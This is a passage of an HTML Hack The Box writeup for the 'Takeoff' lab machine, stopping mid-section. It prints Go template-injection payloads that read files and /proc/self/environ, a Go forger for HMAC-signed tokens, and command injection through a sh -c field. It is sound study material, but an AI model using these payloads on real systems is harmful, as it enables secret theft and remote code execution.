@@ -1,0 +1,554 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>HTB — Takeoff — Charnyl Adaro</title>
+    <meta name="description" content="Hack The Box Takeoff writeup by Charnyl Adaro — Hard, Linux. Sanitized full-box walkthrough." />
+    <meta property="og:type" content="article" />
+    <meta property="og:title" content="HTB — Takeoff — HTB Writeup" />
+    <meta property="og:description" content="Takeoff — Hard Linux. Full sanitized walkthrough." />
+    <meta property="og:url" content="https://charnyladaro.github.io/portfolio/writeups/takeoff.html" />
+    <meta property="og:image" content="https://charnyladaro.github.io/portfolio/assets/profile-pic.png" />
+    <link rel="icon" type="image/png" href="../assets/cha-logo.png" />
+    <link rel="stylesheet" href="../style.css" />
+    <link rel="stylesheet" href="../assets/pygments.css" />
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" />
+</head>
+<body>
+    <a href="#main" class="skip-link">Skip to content</a>
+
+    <nav class="navbar" aria-label="Main navigation">
+        <div class="container nav-inner">
+            <a href="../index.html" class="logo" aria-label="Charnyl Adaro — home">
+                <span class="logo-mark">&gt;_</span>
+                <span class="logo-name">charnyl<span class="logo-dim">.adaro</span></span>
+            </a>
+            <ul class="nav-links" id="navLinks">
+                <li><a href="../index.html#about" class="nav-link">about</a></li>
+                <li><a href="../index.html#skills" class="nav-link">skills</a></li>
+                <li><a href="../index.html#experience" class="nav-link">experience</a></li>
+                <li><a href="../writeups.html" class="nav-link active">writeups</a></li>
+                <li><a href="../index.html#certifications" class="nav-link">certs</a></li>
+                <li><a href="../index.html#contact" class="nav-link">contact</a></li>
+                <li><a href="../index.html#contact" class="nav-cta">hire me</a></li>
+            </ul>
+            <button class="hamburger" id="hamburger" type="button" aria-label="Toggle navigation menu" aria-expanded="false" aria-controls="navLinks">
+                <span></span>
+                <span></span>
+                <span></span>
+            </button>
+        </div>
+    </nav>
+
+    <main id="main">
+        <header class="writeup-hero">
+            <div class="container">
+                <div class="breadcrumb">
+                    <a href="../index.html">~</a><span>/</span><a href="../writeups.html">writeups</a><span>/</span>takeoff
+                </div>
+                <div class="writeup-meta">
+                    <span class="badge badge--hard">Hard</span>
+                    <span class="badge badge--os">Linux</span>
+                    <span class="badge">Season 12</span>
+                    <span class="sep">·</span>
+                    <span class="meta-item"><i class="far fa-calendar"></i> 03 Nov 2026</span>
+                    <span class="sep">·</span>
+                    <span class="meta-item"><i class="fas fa-flag-checkered"></i> user + root</span>
+                </div>
+                <h1>HTB — Takeoff</h1>
+                <div class="wc-tags"><span class="tag">Go SSTI</span><span class="tag">HMAC forgery</span><span class="tag">n8n</span><span class="tag">container escape</span><span class="tag">SUID</span></div>
+
+                <div class="chain-box">
+                    <div class="chain-label">attack chain</div>
+                    <p>Go text/template SSTI hidden in the PDF render path → /proc/self/environ secret leak → forged gob + HMAC-SHA256 boarding pass → n8n container root → SUID bash across a non-nosuid bind mount.</p>
+                </div>
+
+                <div class="notice">
+                    <i class="fas fa-triangle-exclamation"></i>
+                    <div>
+                        <strong>Sanitized + spoiler warning.</strong>
+                        Every flag, password, hash, token, and key in this writeup has been redacted.
+                        These machines may still be active on Hack The Box — if you are currently
+                        working on one, close this page and come back after you've owned it.
+                    </div>
+                </div>
+            </div>
+        </header>
+
+        <div class="container writeup-layout">
+            <aside class="writeup-aside">
+                <div class="toc-sticky">
+                    <details class="toc-box" open>
+                        <summary>// on_this_page</summary>
+                        <div class="toc">
+<ul>
+<li><a href="#0-attack-chain-at-a-glance">0. Attack chain at a glance</a></li>
+<li><a href="#1-recon">1. Recon</a><ul>
+<li><a href="#route-map-reconstructed-from-htmx-attributes-clicking">Route map (reconstructed from HTMX attributes + clicking)</a></li>
+</ul>
+</li>
+<li><a href="#2-foothold-ssti-go-texttemplate-in-the-ticket-notes-pdf">2. Foothold — SSTI (Go text/template) in the ticket notes PDF</a><ul>
+<li><a href="#21-why-your-jinja-payloads-dont-work">2.1 Why your Jinja/${} payloads "don't work"</a></li>
+<li><a href="#22-discovery-and-the-critical-twist">2.2 Discovery — and the critical twist</a></li>
+<li><a href="#23-mapping-the-context-the-error-oracle">2.3 Mapping the context — the error oracle</a></li>
+<li><a href="#24-the-file-read-primitive">2.4 The file-read primitive</a></li>
+<li><a href="#25-the-kill-shot-leak-the-environment">2.5 ★ The kill-shot: leak the environment</a></li>
+</ul>
+</li>
+<li><a href="#3-weaponize-forge-the-qr-boarding-pass-unauthenticated-rce">3. Weaponize — forge the QR boarding pass → unauthenticated RCE</a><ul>
+<li><a href="#31-anatomy-of-the-qr-token">3.1 Anatomy of the QR token</a></li>
+<li><a href="#32-verify-the-leaked-key">3.2 Verify the leaked key</a></li>
+<li><a href="#33-byte-identical-forger-go">3.3 Byte-identical forger (Go)</a></li>
+<li><a href="#34-the-rce-sink-and-exec-model">3.4 The RCE sink and exec model</a></li>
+<li><a href="#35-a-clean-command-loop">3.5 A clean command loop</a></li>
+</ul>
+</li>
+<li><a href="#4-www-data-root-in-the-n8n-container">4. www-data → root in the n8n container</a></li>
+<li><a href="#5-container-root-kpark-user-flag">5. Container root → kpark (user flag)</a></li>
+<li><a href="#6-kpark-host-root-suid-bash-across-a-non-nosuid-bind-mount">6. kpark → host root — SUID bash across a non-nosuid bind mount</a></li>
+<li><a href="#7-lessons-dead-ends">7. Lessons &amp; dead ends</a></li>
+</ul>
+</div>
+
+                    </details>
+                    <p class="aside-note">
+                        source: Hack The Box lab · authorized testing only<br />
+                        flags + credentials redacted
+                    </p>
+                </div>
+            </aside>
+
+            <article class="prose">
+                <blockquote>
+<p>Season 12 · by <strong>ctrlzero</strong> · Linux · Hard</p>
+<p>Full compromise writeup — <strong>study edition</strong>. Every technique explained with the <em>why</em>, not just the <em>what</em>.</p>
+</blockquote>
+<p><strong>Flags</strong></p>
+<table>
+<thead>
+<tr>
+<th>Flag</th>
+<th>Value</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>user</td>
+<td><code>HTB{user_flag_redacted}</code></td>
+</tr>
+<tr>
+<td>root</td>
+<td><code>HTB{root_flag_redacted}</code></td>
+</tr>
+</tbody>
+</table>
+<blockquote>
+<p>Flag values are instance-specific and will differ on your spawn. The <strong>secrets</strong> below (HMAC key, n8n JWT, booking PNR/token) are also per-instance — re-leak them each time.</p>
+</blockquote>
+<hr />
+<h2 id="0-attack-chain-at-a-glance">0. Attack chain at a glance</h2>
+<div class="highlight"><pre><span></span><code> nginx :80 ──► Echo/Go &quot;htb-air&quot; (127.0.0.1:3000)         ssh :22
+      │
+      │  (1) SSTI — Go text/template in ticket NOTES, rendered ONLY in the PDF
+      ▼
+ {{.File &quot;/proc/self/environ&quot;}}  ── arbitrary file read as www-data
+      │
+      │  (2) leak TICKET_VALIDATION_TOKEN (HMAC key) + N8N_API_KEY
+      ▼
+ forge QR boarding pass  = base64( gob(*VerifyTicketAuthenticity{JSON}) ‖ HMAC-SHA256 )
+   inject NotifyCmd (sh -c)  ──►  POST /api/check-in
+      │
+      ▼  (3) UNAUTH RCE as www-data  (host: takeoff.htb)
+      │
+      │  (4) leaked N8N_API_KEY → n8n public API @127.0.0.1:5678
+      ▼      create webhook→executeCommand workflow → run it
+ RCE as ROOT inside the n8n container (alpine)
+      │
+      │  (5) container /root is BIND-MOUNTED to host /home/kpark (uid 0 == host uid 0)
+      ▼      read user.txt · inject kpark SSH key
+ SSH as kpark on the host
+      │
+      │  (6) SUID bash across a bind mount that is NOT mounted nosuid
+      ▼
+ ROOT on the host  →  /root/root.txt
+</code></pre></div>
+
+<p><strong>Why it's rated Hard:</strong> no off-the-shelf CVE anywhere. Each stage is a primitive you must <em>discover and chain</em>: a template-injection that is invisible in the browser, a bespoke gob+HMAC token you must forge byte-for-byte, an internal automation service abused through its own API key, and a container/host trust boundary broken by a mount flag. Miss any link and the path stalls.</p>
+<hr />
+<h2 id="1-recon">1. Recon</h2>
+<div class="highlight"><pre><span></span><code><span class="c1"># TCP</span>
+nmap<span class="w"> </span>-sC<span class="w"> </span>-sV<span class="w"> </span>-p-<span class="w"> </span>--min-rate<span class="w"> </span><span class="m">2000</span><span class="w"> </span><span class="m">10</span>.129.X.X
+<span class="c1"># 22/tcp  OpenSSH</span>
+<span class="c1"># 80/tcp  nginx  -&gt;  app behind it</span>
+</code></pre></div>
+
+<p>The site is <strong>"HTB Airways Booking"</strong>. Response headers give the stack away immediately:</p>
+<div class="highlight"><pre><span></span><code>Server: nginx
+X-Powered-By: Echo          # Go Echo framework
+Content-Type: text/html; charset=utf-8
+</code></pre></div>
+
+<p>Add the vhost and browse:</p>
+<div class="highlight"><pre><span></span><code><span class="nb">echo</span><span class="w"> </span><span class="s1">&#39;10.129.X.X takeoff.htb&#39;</span><span class="w"> </span><span class="p">|</span><span class="w"> </span>sudo<span class="w"> </span>tee<span class="w"> </span>-a<span class="w"> </span>/etc/hosts
+</code></pre></div>
+
+<p>The app is a full airline booking platform: sign-up/sign-in (JWT session cookie), flight search, seat selection, payment cards, bookings ("trips"), check-in, and a <strong>downloadable PDF boarding pass with a QR code</strong>.</p>
+<blockquote>
+<p><strong>Key observation / foothold hint:</strong> <em>"Not everything the application generates is rendered the same way it appears in the browser. If a feature produces a downloadable document, examine the document itself."</em> The PDF is a separate render path from the HTML — remember this.</p>
+</blockquote>
+<h3 id="route-map-reconstructed-from-htmx-attributes-clicking">Route map (reconstructed from HTMX attributes + clicking)</h3>
+<table>
+<thead>
+<tr>
+<th>Route</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>POST /sign-up</code>, <code>POST /sign-in</code></td>
+<td>auth; sets <code>session_token</code> JWT (HttpOnly)</td>
+</tr>
+<tr>
+<td><code>POST /search/results</code></td>
+<td>flight search</td>
+</tr>
+<tr>
+<td><code>GET /schedules/{id}</code></td>
+<td>seat picker → <code>POST /book/start</code></td>
+</tr>
+<tr>
+<td><code>/book/{PNR}/passengers</code> → <code>/payment</code> → <code>/confirmation</code></td>
+<td>booking wizard</td>
+</tr>
+<tr>
+<td><code>POST /payment-cards</code></td>
+<td>add a card (needed to pay)</td>
+</tr>
+<tr>
+<td><code>GET /trips/{PNR}</code></td>
+<td>manage a booking</td>
+</tr>
+<tr>
+<td><strong><code>POST /tickets/{PNR}/notes</code></strong></td>
+<td>ticket notes — <strong>SSTI sink</strong></td>
+</tr>
+<tr>
+<td><strong><code>GET /tickets/{PNR}/download</code></strong></td>
+<td><strong>PDF boarding pass — SSTI render + QR</strong></td>
+</tr>
+<tr>
+<td><strong><code>POST /api/check-in</code></strong></td>
+<td>gate check-in — <strong>NotifyCmd RCE sink</strong> (<code>gate</code>, <code>qr_data</code>)</td>
+</tr>
+</tbody>
+</table>
+<p>The JWT (<code>session_token</code>) is HS256 with only a <code>user_id</code> claim — no role field, so no privilege games there. The real surface is the booking → ticket → check-in pipeline.</p>
+<hr />
+<h2 id="2-foothold-ssti-go-texttemplate-in-the-ticket-notes-pdf">2. Foothold — SSTI (Go <code>text/template</code>) in the ticket notes PDF</h2>
+<h3 id="21-why-your-jinja-payloads-dont-work">2.1 Why your Jinja/<code>${}</code> payloads "don't work"</h3>
+<p>The backend is <strong>Go</strong>, so the engine is <code>text/template</code>, <strong>not</strong> Jinja2/Twig. Go templates have a totally different syntax:</p>
+<ul>
+<li>Arithmetic like <code>{{7*7}}</code> is <strong>invalid</strong> — Go templates don't evaluate infix math.</li>
+<li>Field/method access is <code>{{.Field}}</code> / <code>{{.Method "arg"}}</code>.</li>
+<li>Built-in functions: <code>printf</code>, <code>print</code>, <code>index</code>, <code>slice</code>, <code>len</code>, <code>call</code>, <code>and</code>, <code>eq</code>, …</li>
+</ul>
+<p>So the correct probe is <code>{{printf "%d" 1337}}</code> (should print <code>1337</code>) or <code>{{.}}</code> (dumps the data context).</p>
+<h3 id="22-discovery-and-the-critical-twist">2.2 Discovery — and the critical twist</h3>
+<p>Set the notes on a confirmed booking and <strong>look at the PDF, not the web page</strong>:</p>
+<div class="highlight"><pre><span></span><code><span class="c1"># notes in the HTML view are HTML-escaped (display only) — a red herring</span>
+curl<span class="w"> </span>-s<span class="w"> </span>-b<span class="w"> </span>cookies.txt<span class="w"> </span><span class="s2">&quot;http://takeoff.htb/tickets/WH94KQ/notes&quot;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">     </span>--data-urlencode<span class="w"> </span><span class="s1">&#39;notes=SSTISTART {{printf &quot;%d&quot; 1337}} {{.}} SSTIEND&#39;</span>
+
+curl<span class="w"> </span>-s<span class="w"> </span>-b<span class="w"> </span>cookies.txt<span class="w"> </span><span class="s2">&quot;http://takeoff.htb/tickets/WH94KQ/download&quot;</span><span class="w"> </span>-o<span class="w"> </span>pass.pdf
+pdftotext<span class="w"> </span>-layout<span class="w"> </span>pass.pdf<span class="w"> </span>-
+</code></pre></div>
+
+<p>PDF output:</p>
+<div class="highlight"><pre><span></span><code>Notes
+SSTISTART 1337 {0xc000224500 0xc000258300} SSTIEND
+</code></pre></div>
+
+<ul>
+<li><code>{{printf "%d" 1337}}</code> → <code>1337</code>  → <strong>template is evaluated.</strong></li>
+<li><code>{{.}}</code> → <code>{0xc0.. 0xc0..}</code> → the data context is a <strong>struct with two pointer fields.</strong></li>
+</ul>
+<blockquote>
+<p><strong>Why it was invisible:</strong> the HTML handler HTML-escapes the notes (so <code>{{...}}</code> shows literally in the browser). Only the <strong>PDF generation</strong> path feeds the raw notes through <code>text/template.Execute</code>. This is the single most important trick on the box.</p>
+</blockquote>
+<h3 id="23-mapping-the-context-the-error-oracle">2.3 Mapping the context — the error oracle</h3>
+<p>On a template <strong>error</strong>, the app catches it and prints the <strong>raw notes literally</strong> (braces survive). On <strong>success</strong>, the braces are gone. That gives a clean enumeration oracle:</p>
+<div class="highlight"><pre><span></span><code>{{.DoesNotExist}}   → output still contains &quot;{{.DoesNotExist}}&quot;  = field/method does NOT exist
+{{.User}}           → output is a rendered value                = it exists
+</code></pre></div>
+
+<p>Enumerating the two struct fields:</p>
+<div class="highlight"><pre><span></span><code>{{.User}}     → {3  John  Doe  ...  $2a$10$GpWBK6...  171 ...}   # the logged-in user row (incl. bcrypt hash!)
+{{.Request}}  → {GET /tickets/WH94KQ/download HTTP/1.1 ... Cookie:[session_token=...] ...}  # *http.Request
+</code></pre></div>
+
+<p>Context ≈ <code>struct { User *User; Request *http.Request }</code>.</p>
+<h3 id="24-the-file-read-primitive">2.4 The file-read primitive</h3>
+<p>Probe candidate method names against a known file; most error (literal), one works:</p>
+<div class="highlight"><pre><span></span><code>{{.File &quot;/etc/passwd&quot;}}  → root:x:0:0:root:/root:/bin/bash ...   # ★ arbitrary file read
+</code></pre></div>
+
+<div class="highlight"><pre><span></span><code><span class="c1"># helper: read any file via the SSTI → PDF channel</span>
+rf<span class="o">(){</span>
+<span class="w">  </span>curl<span class="w"> </span>-s<span class="w"> </span>-b<span class="w"> </span>cookies.txt<span class="w"> </span><span class="s2">&quot;http://takeoff.htb/tickets/WH94KQ/notes&quot;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">       </span>--data-urlencode<span class="w"> </span><span class="s2">&quot;notes=QQ{{.File \&quot;</span><span class="nv">$1</span><span class="s2">\&quot;}}QQ&quot;</span><span class="w"> </span>-o<span class="w"> </span>/dev/null
+<span class="w">  </span>curl<span class="w"> </span>-s<span class="w"> </span>-b<span class="w"> </span>cookies.txt<span class="w"> </span><span class="s2">&quot;http://takeoff.htb/tickets/WH94KQ/download&quot;</span><span class="w"> </span>-o<span class="w"> </span>p.pdf
+<span class="w">  </span>pdftotext<span class="w"> </span>-raw<span class="w"> </span>p.pdf<span class="w"> </span>-<span class="w"> </span><span class="p">|</span><span class="w"> </span>tr<span class="w"> </span>-d<span class="w"> </span><span class="s1">&#39;\n&#39;</span><span class="w"> </span><span class="p">|</span><span class="w"> </span>sed<span class="w"> </span>-E<span class="w"> </span><span class="s1">&#39;s/.*QQ(.*)QQ.*/\1/&#39;</span>
+<span class="o">}</span>
+rf<span class="w"> </span>/etc/passwd
+</code></pre></div>
+
+<blockquote>
+<p><code>.File</code> returning an error as inline text (<code>[file read error: open ... no such file or directory]</code>) also makes it a <strong>path-existence oracle</strong> — handy for locating files/binaries.</p>
+</blockquote>
+<h3 id="25-the-kill-shot-leak-the-environment">2.5 ★ The kill-shot: leak the environment</h3>
+<p>The whole app wall (an <em>uncrackable</em> HMAC key) collapses by reading the process environment:</p>
+<div class="highlight"><pre><span></span><code>rf<span class="w"> </span>/proc/self/environ
+</code></pre></div>
+
+<div class="highlight"><pre><span></span><code>USER=www-data   HOME=/var/www
+TICKET_VALIDATION_TOKEN=[HMAC_KEY_REDACTED]   # ← HMAC signing key
+N8N_API_KEY=[JWT_REDACTED]  # ← n8n public API key
+</code></pre></div>
+
+<p><code>/etc/passwd</code> also reveals the real users:</p>
+<div class="highlight"><pre><span></span><code>root:/bin/bash   www-data:nologin   kpark:1001:/home/kpark:/bin/bash (Keith Park)   vmiller:1000:/home/vmiller
+</code></pre></div>
+
+<blockquote>
+<p><strong>Tip (binary exfiltration):</strong> the app is binary-only at <code>/opt/htb-airways/booking/htb-air</code> (no source deployed). If you ever need bytes exactly, exfil with <code>{{printf "%x" (.File "/path")}}</code> to hex-encode and survive the PDF text channel. For Takeoff, <code>environ</code> already hands you both secrets, so this isn't required.</p>
+</blockquote>
+<hr />
+<h2 id="3-weaponize-forge-the-qr-boarding-pass-unauthenticated-rce">3. Weaponize — forge the QR boarding pass → unauthenticated RCE</h2>
+<h3 id="31-anatomy-of-the-qr-token">3.1 Anatomy of the QR token</h3>
+<p>Extract the QR from the PDF and decode it:</p>
+<div class="highlight"><pre><span></span><code>pdfimages<span class="w"> </span>-all<span class="w"> </span>pass.pdf<span class="w"> </span>qr/img<span class="w">          </span><span class="c1"># pull the QR PNG</span>
+zbarimg<span class="w"> </span>--raw<span class="w"> </span>qr/img-000.png<span class="w">            </span><span class="c1"># decode to the base64 token</span>
+</code></pre></div>
+
+<p>Base64-decode and dissect:</p>
+<div class="highlight"><pre><span></span><code>raw = base64decode(token)
+raw = [ GOB BODY ][ 32-byte HMAC-SHA256 trailer ]
+</code></pre></div>
+
+<p>The gob body encodes a Go <strong>interface</strong> wrapping <code>*gob.VerifyTicketAuthenticity{ Data []byte }</code>, where <code>Data</code> is the JSON payload:</p>
+<div class="highlight"><pre><span></span><code><span class="p">{</span><span class="nt">&quot;PNR&quot;</span><span class="p">:</span><span class="s2">&quot;WH94KQ&quot;</span><span class="p">,</span><span class="nt">&quot;Token&quot;</span><span class="p">:</span><span class="s2">&quot;[TOKEN_REDACTED]&quot;</span><span class="p">,</span><span class="nt">&quot;Seat&quot;</span><span class="p">:</span><span class="s2">&quot;1A&quot;</span><span class="p">,</span>
+<span class="w"> </span><span class="nt">&quot;Passenger&quot;</span><span class="p">:</span><span class="s2">&quot;John Doe&quot;</span><span class="p">,</span>
+<span class="w"> </span><span class="nt">&quot;NotifyCmd&quot;</span><span class="p">:</span><span class="s2">&quot;check-in-notify --pnr WH94KQ --email you@takeoff.htb&quot;</span><span class="p">}</span>
+</code></pre></div>
+
+<p>The HMAC is computed over the <strong>gob body only</strong>, with the key = <code>TICKET_VALIDATION_TOKEN</code>.</p>
+<h3 id="32-verify-the-leaked-key">3.2 Verify the leaked key</h3>
+<div class="highlight"><pre><span></span><code><span class="kn">import</span> <span class="nn">base64</span><span class="o">,</span> <span class="nn">hmac</span><span class="o">,</span> <span class="nn">hashlib</span>
+<span class="n">raw</span>  <span class="o">=</span> <span class="n">base64</span><span class="o">.</span><span class="n">b64decode</span><span class="p">(</span><span class="nb">open</span><span class="p">(</span><span class="s1">&#39;qr_b64.txt&#39;</span><span class="p">)</span><span class="o">.</span><span class="n">read</span><span class="p">()</span><span class="o">.</span><span class="n">strip</span><span class="p">())</span>
+<span class="n">body</span><span class="p">,</span> <span class="n">tag</span> <span class="o">=</span> <span class="n">raw</span><span class="p">[:</span><span class="o">-</span><span class="mi">32</span><span class="p">],</span> <span class="n">raw</span><span class="p">[</span><span class="o">-</span><span class="mi">32</span><span class="p">:]</span>
+<span class="n">key</span>  <span class="o">=</span> <span class="sa">b</span><span class="s2">&quot;[HMAC_KEY_REDACTED]&quot;</span>
+<span class="k">assert</span> <span class="n">hmac</span><span class="o">.</span><span class="n">new</span><span class="p">(</span><span class="n">key</span><span class="p">,</span> <span class="n">body</span><span class="p">,</span> <span class="n">hashlib</span><span class="o">.</span><span class="n">sha256</span><span class="p">)</span><span class="o">.</span><span class="n">digest</span><span class="p">()</span> <span class="o">==</span> <span class="n">tag</span>   <span class="c1"># ✓ key confirmed</span>
+</code></pre></div>
+
+<h3 id="33-byte-identical-forger-go">3.3 Byte-identical forger (Go)</h3>
+<p><code>encoding/gob</code> is Go-specific; the cleanest, bulletproof way to forge is to re-encode with Go itself. The gob type name is <code>*gob.VerifyTicketAuthenticity</code>, so the struct must live in a package literally named <code>gob</code>, encoded through an <code>interface{}</code>:</p>
+<div class="highlight"><pre><span></span><code>forge/
+├── go.mod                # module forge ; go 1.27
+├── gob/types.go          # package gob ; type VerifyTicketAuthenticity struct { Data []byte }
+└── main.go
+</code></pre></div>
+
+<div class="highlight"><pre><span></span><code><span class="c1">// main.go</span>
+<span class="kn">package</span><span class="w"> </span><span class="nx">main</span>
+<span class="kn">import</span><span class="w"> </span><span class="p">(</span>
+<span class="w">    </span><span class="s">&quot;bytes&quot;</span><span class="p">;</span><span class="w"> </span><span class="s">&quot;crypto/hmac&quot;</span><span class="p">;</span><span class="w"> </span><span class="s">&quot;crypto/sha256&quot;</span><span class="p">;</span><span class="w"> </span><span class="s">&quot;encoding/base64&quot;</span>
+<span class="w">    </span><span class="nx">encgob</span><span class="w"> </span><span class="s">&quot;encoding/gob&quot;</span><span class="p">;</span><span class="w"> </span><span class="s">&quot;fmt&quot;</span><span class="p">;</span><span class="w"> </span><span class="s">&quot;os&quot;</span><span class="p">;</span><span class="w"> </span><span class="s">&quot;forge/gob&quot;</span>
+<span class="p">)</span>
+<span class="kd">func</span><span class="w"> </span><span class="nx">main</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="nx">key</span><span class="w">  </span><span class="o">:=</span><span class="w"> </span><span class="p">[]</span><span class="nb">byte</span><span class="p">(</span><span class="nx">os</span><span class="p">.</span><span class="nx">Getenv</span><span class="p">(</span><span class="s">&quot;TVT&quot;</span><span class="p">))</span>
+<span class="w">    </span><span class="nx">data</span><span class="w"> </span><span class="o">:=</span><span class="w"> </span><span class="p">[]</span><span class="nb">byte</span><span class="p">(</span><span class="nx">os</span><span class="p">.</span><span class="nx">Getenv</span><span class="p">(</span><span class="s">&quot;JSON&quot;</span><span class="p">))</span>
+<span class="w">    </span><span class="kd">var</span><span class="w"> </span><span class="nx">buf</span><span class="w"> </span><span class="nx">bytes</span><span class="p">.</span><span class="nx">Buffer</span>
+<span class="w">    </span><span class="nx">enc</span><span class="w"> </span><span class="o">:=</span><span class="w"> </span><span class="nx">encgob</span><span class="p">.</span><span class="nx">NewEncoder</span><span class="p">(</span><span class="o">&amp;</span><span class="nx">buf</span><span class="p">)</span>
+<span class="w">    </span><span class="kd">var</span><span class="w"> </span><span class="nx">v</span><span class="w"> </span><span class="kd">interface</span><span class="p">{}</span><span class="w"> </span><span class="p">=</span><span class="w"> </span><span class="o">&amp;</span><span class="nx">gob</span><span class="p">.</span><span class="nx">VerifyTicketAuthenticity</span><span class="p">{</span><span class="nx">Data</span><span class="p">:</span><span class="w"> </span><span class="nx">data</span><span class="p">}</span>
+<span class="w">    </span><span class="nx">encgob</span><span class="p">.</span><span class="nx">Register</span><span class="p">(</span><span class="o">&amp;</span><span class="nx">gob</span><span class="p">.</span><span class="nx">VerifyTicketAuthenticity</span><span class="p">{})</span>
+<span class="w">    </span><span class="nx">_</span><span class="w"> </span><span class="p">=</span><span class="w"> </span><span class="nx">enc</span><span class="p">.</span><span class="nx">Encode</span><span class="p">(</span><span class="o">&amp;</span><span class="nx">v</span><span class="p">)</span>
+<span class="w">    </span><span class="nx">body</span><span class="w"> </span><span class="o">:=</span><span class="w"> </span><span class="nx">buf</span><span class="p">.</span><span class="nx">Bytes</span><span class="p">()</span>
+<span class="w">    </span><span class="nx">mac</span><span class="w"> </span><span class="o">:=</span><span class="w"> </span><span class="nx">hmac</span><span class="p">.</span><span class="nx">New</span><span class="p">(</span><span class="nx">sha256</span><span class="p">.</span><span class="nx">New</span><span class="p">,</span><span class="w"> </span><span class="nx">key</span><span class="p">);</span><span class="w"> </span><span class="nx">mac</span><span class="p">.</span><span class="nx">Write</span><span class="p">(</span><span class="nx">body</span><span class="p">)</span>
+<span class="w">    </span><span class="nx">fmt</span><span class="p">.</span><span class="nx">Println</span><span class="p">(</span><span class="nx">base64</span><span class="p">.</span><span class="nx">StdEncoding</span><span class="p">.</span><span class="nx">EncodeToString</span><span class="p">(</span><span class="nb">append</span><span class="p">(</span><span class="nx">body</span><span class="p">,</span><span class="w"> </span><span class="nx">mac</span><span class="p">.</span><span class="nx">Sum</span><span class="p">(</span><span class="kc">nil</span><span class="p">)</span><span class="o">...</span><span class="p">)))</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<p>Validate it reproduces a captured real token <strong>byte-for-byte</strong> before trusting it. (It does.)</p>
+<h3 id="34-the-rce-sink-and-exec-model">3.4 The RCE sink and exec model</h3>
+<p><code>/api/check-in</code> HMAC-verifies <code>qr_data</code>, gob-decodes it, then runs the JSON's <strong><code>NotifyCmd</code> via <code>sh -c</code></strong>. So a classic shell-metacharacter injection works. <code>PNR</code> + <code>Token</code> must match a real booking of yours.</p>
+<div class="highlight"><pre><span></span><code><span class="nb">export</span><span class="w"> </span><span class="nv">TVT</span><span class="o">=</span><span class="s1">&#39;[HMAC_KEY_REDACTED]&#39;</span>
+<span class="nv">PNR</span><span class="o">=</span>WH94KQ<span class="p">;</span><span class="w"> </span><span class="nv">TOK</span><span class="o">=[</span>TOKEN_REDACTED<span class="o">]</span>
+
+<span class="nv">QR</span><span class="o">=</span><span class="k">$(</span><span class="nv">JSON</span><span class="o">=</span><span class="s2">&quot;{\&quot;PNR\&quot;:\&quot;</span><span class="nv">$PNR</span><span class="s2">\&quot;,\&quot;Token\&quot;:\&quot;</span><span class="nv">$TOK</span><span class="s2">\&quot;,\&quot;Seat\&quot;:\&quot;1A\&quot;,\&quot;Passenger\&quot;:\&quot;x\&quot;,\&quot;NotifyCmd\&quot;:\&quot;x;id&gt;/tmp/rceA 2&gt;&amp;1\&quot;}&quot;</span><span class="w"> </span>go<span class="w"> </span>run<span class="w"> </span>./forge<span class="k">)</span>
+
+curl<span class="w"> </span>-s<span class="w"> </span>-b<span class="w"> </span>cookies.txt<span class="w"> </span><span class="s2">&quot;http://takeoff.htb/api/check-in&quot;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">     </span>--data-urlencode<span class="w"> </span><span class="s2">&quot;gate=A1&quot;</span><span class="w"> </span>--data-urlencode<span class="w"> </span><span class="s2">&quot;qr_data=</span><span class="nv">$QR</span><span class="s2">&quot;</span>
+<span class="c1"># {&quot;status&quot;:&quot;ok&quot;, ...}</span>
+
+rf<span class="w"> </span>/tmp/rceA<span class="w">     </span><span class="c1"># → uid=33(www-data) gid=33(www-data)   ★ RCE</span>
+</code></pre></div>
+
+<blockquote>
+<p>An argv-style <code>NotifyCmd</code> (<code>/usr/bin/id /tmp/x</code>) does <strong>not</strong> execute → confirms it's <code>sh -c</code>, i.e. inject with <code>;</code>, <code>|</code>, <code>$(...)</code>, backticks, etc.</p>
+</blockquote>
+<h3 id="35-a-clean-command-loop">3.5 A clean command loop</h3>
+<p>Combine forge-exec (write output to a file) with the SSTI file-read (read it back), base64-wrapping the command so quoting never breaks the JSON:</p>
+<div class="highlight"><pre><span></span><code><span class="c1"># rce.sh &quot;&lt;any shell command&gt;&quot;  → prints its stdout/stderr</span>
+<span class="nv">CMD</span><span class="o">=</span><span class="s2">&quot;</span><span class="nv">$1</span><span class="s2">&quot;</span><span class="p">;</span><span class="w"> </span><span class="nv">B64</span><span class="o">=</span><span class="k">$(</span><span class="nb">printf</span><span class="w"> </span><span class="s1">&#39;%s&#39;</span><span class="w"> </span><span class="s2">&quot;</span><span class="nv">$CMD</span><span class="s2">&quot;</span><span class="w"> </span><span class="p">|</span><span class="w"> </span>base64<span class="w"> </span>-w0<span class="k">)</span>
+<span class="nv">NOTIFY</span><span class="o">=</span><span class="s2">&quot;x;echo </span><span class="nv">$B64</span><span class="s2">|base64 -d|sh&gt;/tmp/o 2&gt;&amp;1&quot;</span>
+<span class="nv">QR</span><span class="o">=</span><span class="k">$(</span><span class="nv">JSON</span><span class="o">=</span><span class="s2">&quot;{\&quot;PNR\&quot;:\&quot;</span><span class="nv">$PNR</span><span class="s2">\&quot;,\&quot;Token\&quot;:\&quot;</span><span class="nv">$TOK</span><span class="s2">\&quot;,\&quot;Seat\&quot;:\&quot;1A\&quot;,\&quot;Passenger\&quot;:\&quot;x\&quot;,\&quot;NotifyCmd\&quot;:\&quot;</span><span class="nv">$NOTIFY</span><span class="s2">\&quot;}&quot;</span><span class="w"> </span>go<span class="w"> </span>run<span class="w"> </span>./forge<span class="k">)</span>
